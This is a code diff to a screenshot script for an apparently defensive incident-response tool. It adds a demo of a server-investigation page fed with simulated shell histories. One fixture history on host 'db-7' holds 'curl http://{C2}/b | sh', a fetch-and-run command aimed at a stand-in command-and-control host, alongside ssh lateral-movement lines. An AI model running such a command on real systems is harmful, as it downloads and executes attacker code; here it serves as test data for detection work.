@@ -36,7 +36,7 @@ PAGES = {
     "gui_rare": ({"packages": FLEET}, "c_rare", False, ".find"),
     "gui_hunt": ({"packages": FLEET}, "c_hunt", False, "#hunt-tests"),
 }
-want = set(sys.argv[1:]) or {*PAGES, "gui_ask", "gui_start", "gui_investigate", "gui_complete", "gui_findings", "report_preview"}
+want = set(sys.argv[1:]) or {*PAGES, "gui_ask", "gui_start", "gui_investigate", "gui_complete", "gui_findings", "gui_servers", "report_preview"}
 # what this computer has is nobody's business: the start page shows a Windows computer's usual places
 opening.places = lambda: [{"name": n, "path": n} for n in ("Home folder", "Desktop", "Documents", "Downloads", "Drive C:", "Drive E:")]
 
@@ -108,6 +108,19 @@ with tempfile.TemporaryDirectory() as t, sync_playwright() as p:
         tab.wait_for_selector("#main details summary")
         tab.click("#main details:has-text('Finding') >> nth=0 >> summary")
         take(tab, "gui_findings")
+    if "gui_servers" in want:               # the page's own run, with the tests' stand-in for the connections
+        from test_serverruns import C2, HISTORY, in_a_thread
+        said = {"web-9": HISTORY.replace("192.0.2.21", "db-7") + "ssh hmi-1\n", "db-7": f"curl http://{C2}/b | sh\nssh app-5\nssh out-1\n", "app-5": "ls\n", "esx-1": ""}
+        tab = show({"start": True, "out": t / "out", "investigations": Investigations(t / "out", start=in_a_thread(said), ready=lambda: "")}, "s_srv", "#au-go")
+        for box, text in (("#au-linux", "admin@web-9"), ("#au-lacc", "admin"), ("#au-esxi", "esx-1"), ("#au-exclude", "hmi-*"), ("#au-by", "A. Analyst"), ("#au-case", "IR-2026-046")):
+            tab.fill(box, text)
+        tab.check("#au-onward")
+        tab.fill("#au-sscope", "10.0.0.0/24")
+        tab.click("#au-go")
+        tab.wait_for_selector("#complete .find", timeout=120000)
+        tab.click("#nav [data-v=s_srv]")
+        tab.wait_for_selector("#au-run [data-servers]")
+        take(tab, "gui_servers", True)
     if "report_preview" in want:
         subprocess.run([sys.executable, "-m", "afa.cli", "report", "--package", str(CASE / "web-01"), "--out", str(t / "report.html")], check=True, stdout=subprocess.DEVNULL)
         tab = browser.new_context(viewport={"width": 1040, "height": 1180}, device_scale_factor=2).new_page()
